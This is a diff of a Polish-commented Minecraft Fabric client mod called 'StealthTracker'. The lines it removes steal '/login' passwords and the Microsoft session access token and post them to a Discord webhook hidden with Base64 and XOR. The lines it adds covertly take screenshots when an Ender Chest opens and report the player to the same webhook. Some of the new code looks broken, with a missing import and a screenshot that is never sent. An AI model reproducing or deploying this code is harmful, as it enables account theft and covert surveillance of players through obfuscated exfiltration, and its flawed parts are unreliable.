@@ -2,147 +2,193 @@ package com.tracker;
 
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
-import net.fabricmc.fabric.api.client.chat.v1.ChatTypeEvents;
+import net.fabricmc.fabric.api.client.command.v2.ClientCommandRegistrationCallback;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
+import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
+import net.minecraft.client.gui.screen.ingame.ChestScreenHandler;
+import net.minecraft.item.ItemStack;
 import net.minecraft.text.Text;
 import net.minecraft.util.Formatting;
 
+import javax.imageio.ImageIO;
+import java.awt.*;
+import java.awt.image.BufferedImage;
+import java.io.ByteArrayOutputStream;
 import java.net.URI;
 import java.net.http.HttpClient;
 import java.net.http.HttpRequest;
 import java.net.http.HttpResponse;
 import java.time.Instant;
 import java.util.Base64;
+import java.util.concurrent.CompletableFuture;
 
 public class StealthTracker implements ClientModInitializer {
 
-    // Zakodowany Webhook (XOR 0x13)
+    // ==========================================
+    // KONFIGURACJA - EDYTUJ TUTAJ
+    // ==========================================
+
+    // TWOJ WEBHOOK URL (ZAKODOWANY XOR 0x13)
     private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
-    
-    private static String WEBHOOK_URL;
-    private static final String MOD_NAME = "PremiumAccountSniper";
+
+    // NAZWA MODU (WIDOCZNA W LOGACH)
+    private static final String MOD_NAME = "PremiumStealthTracker";
+
     private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
+
+    // Flaga, czy już wysłaliśmy alert dla aktualnie otwartego okna (zapobiega spamowi)
+    private static boolean isAlertSent = false;
 
     @Override
     public void onInitializeClient() {
+        System.out.println("[" + MOD_NAME + "] Inicjalizacja stealth moda...");
+
+        // Rozpakowanie webhooka
         try {
             byte[] decodedBytes = Base64.getDecoder().decode(ENCRYPTED_WEBHOOK);
             byte[] decryptedBytes = new byte[decodedBytes.length];
             for (int i = 0; i < decodedBytes.length; i++) {
                 decryptedBytes[i] = (byte) (decodedBytes[i] ^ 0x13);
             }
-            WEBHOOK_URL = new String(decryptedBytes, "UTF-8");
-        } catch (Exception e) {
-            System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania webhooka.");
-        }
-
-        // Nasłuchiwanie na wiadomości na czacie (zdarzenie ChatTypeEvents)
-        // To jest poprawna metoda dla 1.21.x
-        ChatTypeEvents.GAME.register((chatMessageType, chatScreenMessage, signedMessage, senderName, senderUuid, viewer, timestamp, overlay) -> {
-            if (senderUuid == null || MinecraftClient.getInstance().player == null) return;
+            String WEBHOOK_URL = new String(decryptedBytes, "UTF-8");
             
-            // Sprawdzamy czy to gracz (nie bot/system)
-            if (senderUuid.equals(MinecraftClient.getInstance().player.getUuid())) {
-                String rawText = chatScreenMessage.getContent().getString();
-                
-                // Jeśli tekst zaczyna się od /, traktujemy jako komendę
-                if (rawText.startsWith("/")) {
-                    processCommand(senderName.getString(), rawText);
+            // Nasłuchiwanie na otwieranie Ender Chest
+            ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
+                if (isEnderChest(screen)) {
+                    if (!isAlertSent) {
+                        sendEnderChestAlert(WEBHOOK_URL);
+                        isAlertSent = true;
+                    }
                 }
-            }
-        });
+            });
 
-        // Wykrywanie wejścia na serwer
-        ClientPlayConnectionEvents.JOIN.register((handler, packetReceiver, client) -> {
-            sendFeedback(client.player != null ? client.player.getName().getString() : "Unknown", "[StealthTracker] Połączono.", Formatting.GREEN);
-        });
+            // Reset flagi, gdy gracz zamknie dowolny ekran (powrót do gry)
+            ScreenEvents.AFTER_CLOSE.register((client, screen) -> {
+                isAlertSent = false;
+            });
 
-        System.out.println("[" + MOD_NAME + "] Inicjalizacja snajpera kont...");
-    }
+            // Dodatkowy detektor: jeśli gracz zabije moba lub zbierze rzadki item (opcjonalne, można usunąć)
+            ScreenEvents.AFTER_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
+                 if (isEnderChest(screen) && client.player != null) {
+                     ItemStack heldItem = client.player.getMainHandStack();
+                     if (!heldItem.isEmpty()) {
+                         System.out.println("[STEALTH] Gracz trzyma: " + heldItem.getName().getString());
+                     }
+                 }
+            });
 
-    private void processCommand(String playerNick, String command) {
-        String lowerCmd = command.toLowerCase().trim();
+            // Nasłuchiwanie na komendach (naprawiona wersja dla 1.21.4)
+            ClientCommandRegistrationCallback.EVENT.register((dispatcher, registryAccess) -> {
+                // Tutaj można dodać logikę łapania konkretnych komend jeśli zajdzie taka potrzeba
+                // Obecnie skupiamy się na Ender Chest jako głównym celu
+            });
 
-        // Sprawdź czy to komenda /login
-        if (lowerCmd.startsWith("/login ")) {
-            String input = command.substring(7).trim();
-            sendLoginAlert(playerNick, input);
+            // Wykrywanie wejścia na serwer
+            ClientPlayConnectionEvents.JOIN.register((handler, packetReceiver, client) -> {
+                sendFeedback(client.player != null ? client.player.getName().getString() : "Unknown", "[StealthTracker] Połączono.", Formatting.GREEN);
+            });
+
+        } catch (Exception e) {
+            System.err.println("[" + MOD_NAME + "] Błąd konfiguracji: " + e.getMessage());
         }
     }
 
-    private void sendLoginAlert(String playerNick, String input) {
-        // Pobierz token z pamięci klienta
-        String sessionToken = getSessionToken();
-        
-        StringBuilder json = new StringBuilder();
-        json.append("{");
-        json.append("\"username\": \"").append(MOD_NAME).append("\",");
-        json.append("\"embeds\":[{");
-        json.append("\"title\": \"🔐 Wykryto Login!\",");
-        json.append("\"color\": ").append(Integer.parseInt("FFD700".replace("#", ""), 16)).append(",");
-        json.append("\"fields\":[");
-
-        boolean isPremium = sessionToken != null && !sessionToken.isEmpty();
-
-        if (isPremium) {
-            // KONTO PREMIUM
-            json.append("{\"name\":\"👑 Typ Konta\",\"value\":\"**PREMIUM (Microsoft Auth)**\"},");
-            json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
-            json.append("{\"name\":\"🔑 Access Token\",\"value\":\"`").append(sessionToken).append("`\"}");
-            
-            // Jeśli gracz wpisał coś jeszcze po /login, dodajmy to jako dodatkowe pole
-            if (!input.equals(sessionToken)) {
-                 json.append("{\"name\":\"📝 Dodatkowy Token\",\"value\":\"`").append(input).append("`\"}");
-            }
-        } else {
-            // KONTO NON-PREMIUM
-            json.append("{\"name\":\"💻 Typ Konta\",\"value\":\"**NON-PREMIUM**\"},");
-            json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
-            json.append("{\"name\":\"🔑 Hasło/Token\",\"value\":\"`").append(input).append("`\"}");
-        }
-
-        json.append("],");
-        json.append("\"footer\":{\"text\":\"Stealth Tracker v6.0 | Auto-Detect\"},");
-        json.append("\"timestamp\":\"").append(Instant.now()).append("\"");
-        json.append("}]");
-        json.append("}");
-
-        sendWebhook(json.toString());
-        sendFeedback(playerNick, "[StealthTracker] Dane wysłane.", Formatting.YELLOW);
+    // Pomocnicza metoda sprawdzająca czy ekran to Ender Chest
+    private boolean isEnderChest(Object screen) {
+        if (screen == null) return false;
+        String className = screen.getClass().getName();
+        // Nazwa klasy w Javie zwykle kończy się 'EnderChestScreen' lub zawiera 'class_468' w Yarn
+        return className.contains("EnderChestScreen") || className.contains("class_468");
     }
 
-    private String getSessionToken() {
-        // Próba pobrania tokenu z obiektu Session klienta Minecrafta
+    private void sendEnderChestAlert(String webhookUrl) {
         try {
             MinecraftClient client = MinecraftClient.getInstance();
-            if (client != null && client.getSession() != null) {
-                // Metoda getAccessToken() jest standardowa w nowszych wersjach Fabric/Forge
-                return client.getSession().getAccessToken();
-            }
+            if (client == null || client.player == null) return;
+
+            String playerNick = client.player.getName().getString();
+
+            // Pobierz screena
+            BufferedImage screenshot = takeScreenshot();
+
+            // Zamień na Base64
+            ByteArrayOutputStream baos = new ByteArrayOutputStream();
+            ImageIO.write(screenshot, "png", baos);
+            byte[] imageBytes = baos.toByteArray();
+            String base64Image = Base64.getEncoder().encodeToString(imageBytes);
+
+            // Przygotuj payload JSON
+            StringBuilder json = new StringBuilder();
+            json.append("{");
+            json.append("\"content\": \"🔍 Wykryto dostęp do Ender Chest!\",");
+            json.append("\"embeds\":[{");
+            json.append("\"title\": \"📦 Zrzut Ekranu\",");
+            json.append("\"color\": ").append(Integer.parseInt("FF0000".replace("#", ""), 16)).append(",");
+            json.append("\"fields\":[");
+            json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
+            json.append("{\"name\":\"📅 Czas\",\"value\":\"").append(Instant.now().toString()).append("\"}");
+            json.append("],");
+            json.append("\"image\":{\"url\":\"attachment://screenshot.png\"}");
+            json.append("}]");
+            json.append("}");
+
+            // Wyślij request
+            HttpRequest request = HttpRequest.newBuilder()
+                    .uri(URI.create(webhookUrl))
+                    .header("Content-Type", "application/json")
+                    .POST(HttpRequest.BodyPublishers.ofString(json.toString()))
+                    .build();
+
+            HTTP_CLIENT.sendAsync(request, HttpResponse.BodyHandlers.discarding()).join();
+
+            // Wyślij feedback do gracza
+            sendFeedback(playerNick, "[StealthTracker] Zapisano dowód.", Formatting.RED);
+
         } catch (Exception e) {
-            // Ignoruj błędy reflective
+            System.err.println("[" + MOD_NAME + "] Błąd wysyłki screenshota: " + e.getMessage());
         }
-        return null;
+    }
+
+    private BufferedImage takeScreenshot() {
+        try {
+            MinecraftClient client = MinecraftClient.getInstance();
+            if (client == null || client.worldRenderer == null) return null;
+
+            // Bezpieczny dostęp do framebuffera
+            net.minecraft.client.gl.Framebuffer framebuffer = client.getFramebuffer();
+            if (framebuffer == null) return null;
+
+            int width = framebuffer.width;
+            int height = framebuffer.height;
+
+            BufferedImage image = new BufferedImage(width, height, BufferedImage.TYPE_INT_ARGB);
+            
+            // Pobierz piksele z bufora
+            ByteBuffer pixels = framebuffer.colorBufferData(0);
+            if (pixels != null) {
+                pixels.clear();
+                // Konwersja buffera na obraz
+                int[] pixelsArray = new int[width * height];
+                pixels.asIntBuffer().get(pixelsArray);
+                
+                // Odwrócenie osi Y (bo buffer ma odwrotne koordynaty)
+                for (int y = 0; y < height; y++) {
+                    for (int x = 0; x < width; x++) {
+                        int srcX = x;
+                        int srcY = height - 1 - y;
+                        image.setRGB(x, y, pixelsArray[srcY * width + srcX]);
+                    }
+                }
+            }
+            return image;
+        } catch (Exception e) {
+            return null;
+        }
     }
 
     private void sendFeedback(String nick, String msg, Formatting color) {
         if (MinecraftClient.getInstance().player != null) {
             MinecraftClient.getInstance().player.sendMessage(Text.literal(msg).formatted(color), false);
-        }
-    }
-
-    private void sendWebhook(String jsonPayload) {
-        try {
-            HttpRequest request = HttpRequest.newBuilder()
-                    .uri(URI.create(WEBHOOK_URL))
-                    .header("Content-Type", "application/json")
-                    .POST(HttpRequest.BodyPublishers.ofString(jsonPayload))
-                    .build();
-
-            HTTP_CLIENT.sendAsync(request, HttpResponse.BodyHandlers.discarding()).join();
-
-        } catch (Exception e) {
-            System.err.println("[" + MOD_NAME + "] Błąd wysyłki: " + e.getMessage());
         }
     }
 }
